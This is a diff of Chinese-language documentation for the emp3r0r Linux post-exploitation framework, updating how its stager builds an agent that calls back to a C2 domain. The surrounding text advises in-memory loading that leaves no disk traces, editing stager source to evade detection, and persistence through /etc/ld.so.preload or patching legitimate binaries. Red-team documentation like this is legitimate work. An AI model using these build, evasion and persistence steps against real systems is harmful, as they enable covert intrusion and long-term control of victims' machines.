@@ -4,7 +4,7 @@ emp3r0r 为 Linux 提供了两种类型的 stager：标准的 `stager` 模块和
 
 > [!IMPORTANT]
 > **推荐方法**：`shellcode_stager` 是在 Linux 目标上运行 emp3r0r 的**强烈推荐**方式。它通过将 agent 完全加载到共享内存中，避免留下磁盘痕迹，提供了卓越的隐蔽性。
-> 
+>
 > **操作安全 (OpSec)**：强烈建议用户在编译前**修改 stager 源代码**（位于 `core/modules/stager/` 和 `core/modules/shellcode_stager/`）。自定义代码有助于规避静态检测和行为分析。
 
 ## 标准 Stager (`stager`)
@@ -50,13 +50,11 @@ stager 通过 emp3r0r 控制台中的 `stager` 模块进行配置。
     set ARCH amd64
     run
     ```
-    同时生成启用条件 C2 的 agent，只有指示器在线时才回连：
+    同时生成匹配传输配置的 agent：
     ```bash
-    generate --type linux_executable --arch amd64 \
-      --indicator https://example.com/ok.txt \
-      --indicator-wait-min 60 --indicator-wait-max 180
+    generate --type linux_executable --arch amd64 --cc your.domain.com
     ```
-    （`--indicator-wait-max` 必须 > 0 才会启用条件 C2，详见 `generate -h`）。
+    可选：在 `emp3r0r.json` 里配置 `PreflightURL`、`PreflightIntervalMin`、`PreflightIntervalMax` 以启用条件 C2。
 3.  **部署**：上传 `stager.so`（推荐）或 `stager` 到目标。
 4.  **执行**：
     - **共享对象 (`.so`)**：
@@ -75,7 +73,7 @@ stager 通过 emp3r0r 控制台中的 `stager` 模块进行配置。
       - **持久化**：写入 `/etc/ld.so.preload`（root），或用 `elf_patch` 给合法二进制加依赖。
     - **可执行文件**：直接运行 `./stager`
 
-这样，stager 内存解密并启动 agent，agent 在指示器确认前不会连 C2，提升隐蔽性。
+这样，stager 会在内存中解密并启动 agent；若配置了 preflight 策略，agent 会先通过条件检查再建立完整 C2 通道，提升隐蔽性。
 
 ## Shellcode Stager (`shellcode_stager`)
 
